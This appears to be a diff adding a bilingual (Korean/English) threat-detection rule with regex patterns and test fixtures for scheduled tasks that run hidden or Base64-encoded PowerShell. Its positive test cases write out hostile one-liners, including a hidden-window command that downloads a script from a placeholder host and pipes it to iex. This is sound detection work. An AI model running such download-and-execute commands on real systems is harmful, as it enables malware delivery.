@@ -1,0 +1,42 @@
+id: MH-TASK-003
+severity: high
+source: tasks
+attack: [T1053.005, T1059.001, T1027]
+title:
+  ko: 숨긴 PowerShell 을 실행하는 예약 작업
+  en: Scheduled task runs obfuscated PowerShell
+description:
+  ko: 예약 작업이 Base64 로 인코딩된 PowerShell 을 실행하거나, 숨김 창으로 무언가를 내려받습니다.
+  en: A scheduled task runs Base64-encoded PowerShell or downloads something in a hidden window.
+recommendation:
+  ko: 인코딩된 부분을 디코딩해 내용을 확인하고, 다운로드 주소가 있으면 기록해 둔 뒤 작업을 비활성화하세요.
+  en: Decode the payload, note any download URLs, then disable the task.
+match:
+  any:
+    - all:
+        - field: command
+          regex: '(powershell|pwsh)'
+        - any:
+            - field: command
+              regex: '\s[-/]e(c|nc|ncodedcommand)?\s+[A-Za-z0-9+/=]{20,}'
+            - field: command
+              regex: 'FromBase64String'
+            - all:
+                - field: command
+                  regex: '\s[-/]w(indowstyle)?\s+h(idden)?\b'
+                - field: command
+                  regex: '(DownloadString|DownloadFile|Invoke-WebRequest|\biwr\b|Invoke-RestMethod|\birm\b|Net\.WebClient|Start-BitsTransfer)'
+    # 이름을 바꾼 PowerShell 복사본 (예: KB5019959.exe -w hidden -enc ...)
+    - all:
+        - field: arguments
+          regex: '(^|\s)[-/]w(indowstyle)?\s+h(idden)?\b'
+        - field: arguments
+          regex: '(^|\s)[-/]e(c|nc|ncodedcommand)?\s+[A-Za-z0-9+/=]{20,}'
+evidence: [full_name, command, author]
+tests:
+  positive:
+    - {task_path: '\', task_name: Updater, command: 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA'}
+    - {task_path: '\', task_name: Sync, command: 'powershell -WindowStyle Hidden -c iwr http://x.example/a.ps1 | iex'}
+    - {task_path: '\Microsoft\Windows\Google\', task_name: QC, command: 'C:\ProgramData\Google\KB5019959.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA', arguments: '-w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA'}
+  negative:
+    - {task_path: '\', task_name: Backup, command: 'powershell.exe -File C:\scripts\backup.ps1'}
